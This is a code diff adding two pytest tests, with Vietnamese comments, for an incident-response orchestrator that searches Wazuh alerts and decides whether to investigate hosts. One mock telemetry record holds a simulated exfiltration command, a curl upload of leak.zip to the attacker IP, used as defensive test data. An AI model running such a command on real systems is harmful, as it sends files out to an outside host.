@@ -156,3 +156,112 @@ class TestTimeBasedInvestigation:
         # Ưu tiên biến môi trường WAZUH_MIN_ALERT_LEVEL nếu có
         monkeypatch.setenv("WAZUH_MIN_ALERT_LEVEL", "5")
         assert listener.get_default_min_level() == 5
+    # =========================================================================
+    # 5. TEST KHẮC PHỤC LOOKBACK EARLY-EXIT KHI GẶP ALERT RÁC CẤP THẤP
+    # =========================================================================
+    def test_lookback_expands_past_low_severity_noise_to_find_breach(self, monkeypatch):
+        """
+        Kiểm tra cơ chế khắc phục Early-Exit:
+        Nếu ở bước 1h chỉ có alert rác (level 3, Unknown Alert), hệ thống KHÔNG dừng lại,
+        mà tiếp tục mở rộng sang 7 ngày để bắt được đợt tấn công thực sự (level 10).
+        """
+        client = WazuhLiveClient(cfg={"timeout": 1, "recent_hours": 1, "trigger_min_level": 10})
+        target_ioc = "10.10.50.25"
+
+        now = datetime.now(timezone.utc)
+        noise_hit = {
+            "id": "noise-1",
+            "timestamp": (now - timedelta(minutes=20)).isoformat(),
+            "data": {"srcip": target_ioc, "dstip": "10.10.40.10"},
+            "rule": {"level": 3, "description": "Unknown Alert"}
+        }
+
+        breach_hit = {
+            "id": "breach-1",
+            "timestamp": (now - timedelta(hours=5)).isoformat(),
+            "data": {"srcip": target_ioc, "dstip": "10.10.40.10"},
+            "rule": {"level": 10, "description": "Data Exfiltration on Host"}
+        }
+
+        call_seq = [
+            [noise_hit],
+            [noise_hit, breach_hit]
+        ]
+        calls = []
+
+        def mock_query(bounded_query):
+            idx = len(calls)
+            calls.append(bounded_query)
+            if idx < len(call_seq):
+                return call_seq[idx]
+            return call_seq[-1]
+
+        monkeypatch.setattr(client, "_query_indexer", mock_query)
+
+        active_hits = client.search_alerts_by_ioc(target_ioc)
+
+        # PHẢI mở rộng sang lần 2 (call count == 2), KHÔNG được dừng non ở lần 1
+        assert len(calls) == 2
+        hit_ids = [h["id"] for h in active_hits]
+        assert "breach-1" in hit_ids
+        assert client.last_search.get("status") == "matched"
+
+    # =========================================================================
+    # 6. TEST KHẮC PHỤC PLAYBOOK SUPPRESSION KHI ĐÃ CÓ MÁY NẠN NHÂN CỤ THỂ
+    # =========================================================================
+    def test_playbook_network_does_not_suppress_host_investigation_when_victim_identified(self, monkeypatch):
+        """
+        Kiểm tra cơ chế chống triệt tiêu điều tra Host:
+        Dù playbook ban đầu là Network (T1595), nếu đã nhận diện được máy nạn nhân cụ thể (10.10.40.10 / agent 005),
+        hệ thống bắt buộc phải gán target_domains = ['host', 'network'] và không được SKIP host_node.
+        """
+        from orchestrator.nodes import triage_node, host_node
+
+        with tempfile.TemporaryDirectory() as tmp_dir:
+            now = datetime.now(timezone.utc)
+            scan_alert = {
+                "id": "scan-1",
+                "timestamp": now.isoformat(),
+                "agent": {"id": "005", "ip": "10.10.40.10"},
+                "data": {"srcip": "10.10.50.25", "dstip": "10.10.40.10"},
+                "rule": {"level": 10, "description": "Port scan against host"}
+            }
+
+            class MockWazuhClient:
+                def __init__(self, *args, **kwargs):
+                    self.last_search = {
+                        "status": "matched",
+                        "time_range": {"gte": (now - timedelta(hours=1)).isoformat(), "lte": now.isoformat()}
+                    }
+                    self.query_audit = []
+                    self.cfg = {"trigger_min_level": 10}
+
+                def search_alerts_by_ioc(self, ioc, **kwargs):
+                    return [scan_alert]
+
+                def enrich_endpoint_telemetry(self, dest_ip, **kwargs):
+                    return [{
+                        "timestamp": now.isoformat(),
+                        "agent": {"id": "005"},
+                        "data": {"win": {"eventdata": {"commandLine": "curl -F file=@leak.zip http://10.10.50.25"}}}
+                    }]
+
+            monkeypatch.setattr("orchestrator.wazuh_api_client.WazuhLiveClient", MockWazuhClient)
+
+            state = {
+                "ioc": "10.10.50.25",
+                "mode": "wazuh_live",
+                "output_dir": tmp_dir,
+                "verification_chain": []
+            }
+
+            triage_res = triage_node(state)
+
+            assert "host" in triage_res["target_domains"]
+            assert "network" in triage_res["target_domains"]
+            assert triage_res["investigation_tier"] == "full_ir"
+
+            state.update(triage_res)
+            host_res = host_node(state)
+            assert host_res["host_evidence"].get("status") != "SKIPPED"
+
